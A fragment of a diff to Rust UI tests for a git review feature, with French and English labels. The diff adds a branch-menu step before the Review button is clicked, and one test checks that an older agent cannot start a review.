     for label in ["par rapport à main", "↑2 ↓1", "main a avancé d'un commit depuis le départ de cette branche", "Tous les commits (2)", "3 fichiers modifiés", "+14", "−3"] {
@@ -6410,6 +6660,7 @@ fn the_review_in_english() {
     shop_group(&mut h);
     h.state_mut().dispatch(vec![shop_worktrees("p-shop"), folder_changes("p-shop", "/home/me/shop", "main")]);
     steps(&mut h, 3);
+    branch_menu(&mut h);
     h.get_by_label("Review").click();
     steps(&mut h, 3);
     answer_review(&mut h, "p-shop", Some(review_summary(protocol::ReviewState::Ahead)), None);
@@ -6450,6 +6701,7 @@ fn an_older_agent_disables_review_and_merges_tags_and_crossed_histories_are_said
     };
     h.state_mut().dispatch(vec![hello(false), shop_worktrees("p-shop"), folder_changes("p-shop", "/home/me/shop", "main")]);
     steps(&mut h, 3);
+    branch_menu(&mut h);
     h.get_by_label("Relire").click();
     steps(&mut h, 3);
     assert!(review_cmds(&h).is_empty() && !h.state().world.changes_open, "an older agent cannot review: disabled");
